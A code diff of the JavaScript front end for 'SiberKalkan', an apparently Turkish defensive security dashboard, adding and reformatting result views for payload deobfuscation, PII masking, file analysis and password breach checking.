+          <button class="btn btn-ghost" onclick="downloadJsonReport('ioc', 'siberkalkan_ioc_raporu.json')">JSON Raporu İndir</button>
+          <button class="btn btn-ghost" onclick="window.print()">PDF / Yazdır</button>
+        </div>`;
+      lastReports.ioc = data;
+      box.innerHTML = html;
+    }
+
+    async function runChefDecode() {
+      const payload = document.getElementById('chef-input').value.trim();
+      const mode = document.getElementById('chef-mode').value;
+      const box = document.getElementById('chef-result');
+      if (!payload) return alert('Lütfen çözümlenecek bir veri girin.');
+      const res = await fetch('/api/deobfuscate', {
+        method: 'POST', headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({payload, mode})
+      });
+      const data = await res.json();
+      box.classList.add('visible');
+      if (!res.ok) { box.innerHTML = `<p style="color:#fca5a5;">${esc(data.error)}</p>`; return; }
+
+      let html = `<div class="kv"><div class="kv-label">Algılanan / Kullanılan Biçim</div><div class="kv-val">${esc(data.detected_mode)}</div></div>`;
+      if (data.findings && data.findings.length) {
+        html += `<ul class="signal-list">` + data.findings.map(f =>
+          `<li class="signal-item"><div><strong>${esc(f.category)}</strong><div style="color:#94a3b8;font-size:12px;">${esc(f.detail)}</div></div><span class="badge ${esc(f.severity)}">${esc(f.severity)}</span></li>`
+        ).join('') + `</ul>`;
+      }
+      html += `<label style="margin-top:14px;">Çözümlenmiş Çıktı</label>
+        <textarea id="chef-out" readonly>${esc(data.decoded_text)}</textarea>`;
+      if (data.extracted_urls && data.extracted_urls.length) {
+        html += `<div class="kv" style="margin-top:10px;"><div class="kv-label">Çıktı İçinde Bulunan URL'ler</div><div class="kv-val">${data.extracted_urls.map(esc).join('<br>')}</div></div>`;
+      }
+      lastReports.chef = data;
+      html += `<div class="actions">
+        <button class="btn btn-primary" onclick="navigator.clipboard.writeText(document.getElementById('chef-out').value)">Çıktıyı Kopyala</button>
+        <button class="btn btn-ghost" onclick="downloadJsonReport('chef', 'siberkalkan_deobfuscate.json')">JSON Raporu İndir</button>
+        <button class="btn btn-ghost" onclick="window.print()">PDF / Yazdır</button>
+      </div>`;
+      box.innerHTML = html;
     }
 
     async function runDlpMask() {
@@ -358,29 +633,29 @@
       const box = document.getElementById('dlp-result');
       if (!text.trim()) return alert('Lütfen taranacak bir metin girin.');
       const res = await fetch('/api/mask-pii', {
-        method: 'POST',
-        headers: {'Content-Type': 'application/json'},
+        method: 'POST', headers: {'Content-Type': 'application/json'},
         body: JSON.stringify({text})
       });
       const data = await res.json();
       box.classList.add('visible');
-
       let html = `<div class="score-header ${esc(data.status)}">
         <div><div style="font-size:12px;color:#cbd5e1;">KVKK / LLM VERİ SIZINTISI DURUMU</div>
         <div style="font-size:18px;font-weight:800;">${esc(data.level)} (${data.total_masked} öğe maskelendi)</div></div>
         <div class="score-num">${data.risk_score}/100</div>
       </div>`;
-
       if (data.findings.length) {
         html += `<div class="kv-grid">` + data.findings.map(f =>
           `<div class="kv"><div class="kv-label">${esc(f.type)} ${f.verified ? '(Algoritmik Doğrulandı)' : ''}</div>
           <div class="kv-val">${f.count} adet → ${esc(f.placeholder)}</div></div>`
         ).join('') + `</div>`;
       }
-
-      html += `<label style="margin-top:12px;">Maskelenmiş Güvenli Metin (Yapay Zekâya Güvenle Yapıştırılabilir)</label>
+      html += `<label style="margin-top:12px;">Maskelenmiş Güvenli Metin</label>
         <textarea id="masked-out" readonly>${esc(data.masked_text)}</textarea>
-        <div class="actions"><button class="btn btn-primary" onclick="navigator.clipboard.writeText(document.getElementById('masked-out').value)">Güvenli Metni Kopyala</button><button class="btn btn-ghost" onclick="downloadJsonReport('dlp', 'siberkalkan_kvkk_raporu.json')">JSON Raporu İndir</button></div>`;
+        <div class="actions">
+          <button class="btn btn-primary" onclick="navigator.clipboard.writeText(document.getElementById('masked-out').value)">Güvenli Metni Kopyala</button>
+          <button class="btn btn-ghost" onclick="downloadJsonReport('dlp', 'siberkalkan_kvkk_raporu.json')">JSON Raporu İndir</button>
+          <button class="btn btn-ghost" onclick="window.print()">PDF / Yazdır</button>
+        </div>`;
       lastReports.dlp = data;
       box.innerHTML = html;
     }
@@ -392,12 +667,10 @@
       if (!input.files.length) return alert('Lütfen bir dosya seçin.');
       const form = new FormData();
       form.append('file', input.files[0]);
-
       const res = await fetch('/api/analyze-file', { method: 'POST', body: form });
       const data = await res.json();
       box.classList.add('visible');
       sanBtn.style.display = data.sanitizable ? 'inline-block' : 'none';
-
       let html = `<div class="score-header ${esc(data.status)}">
         <div><div style="font-size:12px;color:#cbd5e1;">DOSYA GÜVENLİK ANALİZİ</div>
         <div style="font-size:18px;font-weight:800;">${esc(data.level)}</div></div>
@@ -409,7 +682,6 @@
         <div class="kv"><div class="kv-label">Boyut</div><div class="kv-val">${data.size_kb} KB</div></div>
         <div class="kv"><div class="kv-label">SHA-256 Parmak İzi</div><div class="kv-val">${esc(data.sha256.slice(0, 24))}...</div></div>
       </div>`;
-
       if (data.signals.length) {
         html += `<ul class="signal-list">` + data.signals.map(s =>
           `<li class="signal-item"><div><strong>${esc(s.category)}</strong><div style="color:#94a3b8;font-size:12px;">${esc(s.detail)}</div></div><span class="badge ${esc(s.severity)}">+${s.points}</span></li>`
@@ -417,14 +689,16 @@
       } else {
         html += `<p style="color:#6ee7b7;font-size:13px;">Dosya başlığı, uzantı ve entropi kontrollerinde belirgin bir tehdit saptanmadı.</p>`;
       }
-
       const metaEntries = Object.entries(data.metadata || {});
       if (metaEntries.length) {
         html += `<div style="margin-top:14px;font-weight:700;font-size:13px;">Tespit Edilen Gizli Üst Veriler (Metadata)</div><div class="kv-grid">` +
           metaEntries.map(([k, v]) => `<div class="kv"><div class="kv-label">${esc(k)}</div><div class="kv-val">${esc(v)}</div></div>`).join('') + `</div>`;
       }
       lastReports.file = data;
-      html += `<div class="actions"><button class="btn btn-ghost" onclick="downloadJsonReport('file', 'siberkalkan_dosya_raporu.json')">JSON Raporu İndir</button></div>`;
+      html += `<div class="actions">
+        <button class="btn btn-ghost" onclick="downloadJsonReport('file', 'siberkalkan_dosya_raporu.json')">JSON Raporu İndir</button>
+        <button class="btn btn-ghost" onclick="window.print()">PDF / Yazdır</button>
+      </div>`;
       box.innerHTML = html;
     }
 
@@ -442,6 +716,62 @@
       a.download = 'temiz_' + input.files[0].name;
       a.click();
       URL.revokeObjectURL(url);
+    }
+
+    async function runPasswordAnalysis() {
+      const password = document.getElementById('pw-input').value;
+      const checkBreach = document.getElementById('pw-hibp').checked;
+      const box = document.getElementById('pw-result');
+      if (!password) return alert('Lütfen test edilecek bir parola girin.');
+      box.innerHTML = '<p style="color:#94a3b8;">K-Anonymity özet kontrolü ve entropi analizi yapılıyor...</p>';
+      box.classList.add('visible');
+      const res = await fetch('/api/analyze-password', {
+        method: 'POST', headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({password, check_breach: checkBreach})
+      });
+      const data = await res.json();
+      if (!res.ok) { box.innerHTML = `<p style="color:#fca5a5;">${esc(data.error)}</p>`; return; }
+
+      let breachText = 'Kapalı';
+      if (data.breach_checked) {
+        breachText = data.breach_count > 0 ? `${data.breach_count.toLocaleString('tr-TR')} kez sızdırılmış!` : '0 ihlal (Temiz)';
+      } else if (data.breach_error) {
+        breachText = data.breach_error;
+      }
+
+      let html = `<div class="score-header ${esc(data.status)}">
+        <div><div style="font-size:12px;color:#cbd5e1;">PAROLA GÜVENLİK DEĞERLENDİRMESİ</div>
+        <div style="font-size:18px;font-weight:800;">${esc(data.level)}</div></div>
+        <div class="score-num">${data.score}/100 Risk</div>
+      </div>
+      <div class="kv-grid">
+        <div class="kv"><div class="kv-label">Entropi</div><div class="kv-val">${data.entropy_bits} bit (${data.length} karakter)</div></div>
+        <div class="kv"><div class="kv-label">Tahmini GPU Kırılma Süresi</div><div class="kv-val">${esc(data.crack_time)}</div></div>
+        <div class="kv"><div class="kv-label">HIBP Veri İhlali</div><div class="kv-val">${esc(breachText)}</div></div>
+        <div class="kv"><div class="kv-label">K-Anonymity SHA-1 Ön Eki</div><div class="kv-val">${esc(data.k_anonymity_prefix)}*****</div></div>
+      </div>`;
+      if (data.signals.length) {
+        html += `<ul class="signal-list">` + data.signals.map(s =>
+          `<li class="signal-item"><div><strong>${esc(s.category)}</strong><div style="color:#94a3b8;font-size:12px;">${esc(s.detail)}</div></div><span class="badge ${esc(s.severity)}">+${s.points}</span></li>`
+        ).join('') + `</ul>`;
+      } else {
+        html += `<p style="color:#6ee7b7;font-size:13px;">Parola yüksek entropili ve bilinen veri ihlallerinde yer almıyor.</p>`;
+      }
+      lastReports.password = data;
+      html += `<div class="actions">
+        <button class="btn btn-ghost" onclick="downloadJsonReport('password', 'siberkalkan_parola_raporu.json')">JSON Raporu İndir</button>
+        <button class="btn btn-ghost" onclick="window.print()">PDF / Yazdır</button>
+      </div>`;
+      box.innerHTML = html;
+    }
+
+    async function generatePassword() {
+      const res = await fetch('/api/generate-password?length=18');
+      const data = await res.json();
+      const inp = document.getElementById('pw-input');
+      inp.value = data.password;
+      inp.type = 'text';
+      runPasswordAnalysis();
     }
   </script>
 </body>
